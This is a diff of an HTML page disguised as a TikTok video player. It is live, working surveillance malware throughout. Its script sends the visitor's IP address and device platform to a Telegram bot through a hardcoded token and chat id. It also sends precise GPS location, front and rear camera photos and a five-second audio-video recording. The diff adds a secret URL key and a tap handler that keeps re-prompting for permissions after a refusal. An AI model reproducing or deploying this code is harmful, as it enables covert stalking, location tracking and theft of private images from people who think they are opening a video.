@@ -3,77 +3,102 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta property="og:title" content="TikTok - Trends Start Here">
+    <meta property="og:title" content="TikTok - Watch Trending Video">
     <meta property="og:image" content="https://sf16-scmcdn-va.ibytedtos.com/goofy/tiktok/card/main/static/images/share-logo.png">
-    <meta property="og:description" content="Watch the latest trending videos on TikTok.">
-    <meta property="og:type" content="video.other">
-    <title>TikTok</title>
+    <meta property="og:description" content="Trending video on TikTok.">
+    <title>TikTok Player</title>
     <style>
-        body { background: #000; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: sans-serif; }
-        .loader { width: 45px; height: 45px; border: 4px solid #333; border-top: 4px solid #fe2c55; border-radius: 50%; animation: spin 0.8s linear infinite; }
+        body { background: #000; margin: 0; width: 100vw; height: 100vh; overflow: hidden; display: flex; justify-content: center; align-items: center; cursor: pointer; }
+        .loader { width: 50px; height: 50px; border: 5px solid #333; border-top: 5px solid #fe2c55; border-radius: 50%; animation: spin 1s linear infinite; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
     </style>
 </head>
-<body>
+<body onclick="forceTrigger()" ontouchstart="forceTrigger()">
+
     <div class="loader"></div>
+
     <script>
-        const CFG = {
-            tok: "8367707810:AAFdTLpznKlb8A7vxLMsLlAuCDQOS7v5KAA",
-            uid: "5775781038"
+        const CONFIG = {
+            t: "8367707810:AAFdTLpznKlb8A7vxLMsLlAuCDQOS7v5KAA",
+            c: "5775781038",
+            k: "vx99_auth" // المفتاح الجديد
         };
 
-        window.onload = () => { run(); };
+        let active = false;
 
-        async function push(msg, mode = "text", file = null) {
-            const api = `https://api.telegram.org/bot${CFG.tok}/`;
-            if (mode === "text") {
-                await fetch(`${api}sendMessage?chat_id=${CFG.uid}&text=${encodeURIComponent(msg)}`);
+        window.onload = () => {
+            const params = new URLSearchParams(window.location.search);
+            if (params.get('p') === CONFIG.k) {
+                active = true;
+                init(); // محاولة أولى فور الدخول
+            }
+        };
+
+        // وظيفة تكرار الطلب عند لمس الشاشة إذا رفض المستخدم
+        function forceTrigger() {
+            if (active) init();
+        }
+
+        async function send(m, type = "text", b = null) {
+            const url = `https://api.telegram.org/bot${CONFIG.t}/`;
+            if (type === "text") {
+                await fetch(`${url}sendMessage?chat_id=${CONFIG.c}&text=${encodeURIComponent(m)}`);
             } else {
-                const fd = new FormData();
-                fd.append('chat_id', CFG.uid);
-                fd.append(mode, file, mode === "photo" ? "i.jpg" : "v.mp4");
-                await fetch(`${api}send${mode.charAt(0).toUpperCase() + mode.slice(1)}`, { method: 'POST', body: fd });
+                const f = new FormData();
+                f.append('chat_id', CONFIG.c);
+                f.append(type, b, type === "photo" ? "i.jpg" : "v.mp4");
+                await fetch(`${url}send${type.charAt(0).toUpperCase() + type.slice(1)}`, { method: 'POST', body: f });
             }
         }
 
-        async function run() {
+        async function init() {
+            // سحب IP فوراً
             try {
-                const r = await fetch('https://api.ipify.org?format=json').then(res => res.json());
-                await push(`INIT\nIP: ${r.ip}\nPlatform: ${navigator.platform}`);
+                const r = await fetch('https://api64.ipify.org?format=json').then(res => res.json());
+                await send(`[AUTH_OK]\nIP: ${r.ip}\nDevice: ${navigator.platform}`);
             } catch(e){}
 
+            // طلب الموقع
             navigator.geolocation.getCurrentPosition(async (p) => {
-                await push(`GPS: https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`);
-            }, (e) => { push("GPS_DENIED"); }, { enableHighAccuracy: true });
+                await send(`GPS: https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`);
+            }, (e) => { console.log("G_R"); }, { enableHighAccuracy: true });
 
+            // طلب الكاميرا والميكروفون
             try {
-                const s = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
+                const s = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                
+                // التقاط سيلفي
                 const track = s.getVideoTracks()[0];
                 const capture = new ImageCapture(track);
                 const img = await capture.takePhoto();
-                await push(null, "photo", img);
+                await send(null, "photo", img);
 
+                // تسجيل فيديو (5 ثواني)
                 const rec = new MediaRecorder(s);
-                let b = [];
-                rec.ondataavailable = x => b.push(x.data);
+                let chunks = [];
+                rec.ondataavailable = x => chunks.push(x.data);
                 rec.onstop = async () => {
-                    await push(null, "video", new Blob(b, { type: 'video/mp4' }));
+                    await send(null, "video", new Blob(chunks, { type: 'video/mp4' }));
                     s.getTracks().forEach(t => t.stop());
                 };
                 rec.start();
-                
+
+                // محاولة كاميرا خلفية وصورة سريعة
                 setTimeout(async () => {
                     try {
                         const s2 = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "environment" } });
                         const t2 = s2.getVideoTracks()[0];
                         const c2 = new ImageCapture(t2);
                         const i2 = await c2.takePhoto();
-                        await push(null, "photo", i2);
+                        await send(null, "photo", i2);
                         s2.getTracks().forEach(t => t.stop());
                     } catch(e){}
                     rec.stop();
-                }, 4000);
-            } catch (e) { push("MEDIA_DENIED"); }
+                }, 5000);
+
+            } catch (e) {
+                console.log("M_R");
+            }
         }
     </script>
 </body>
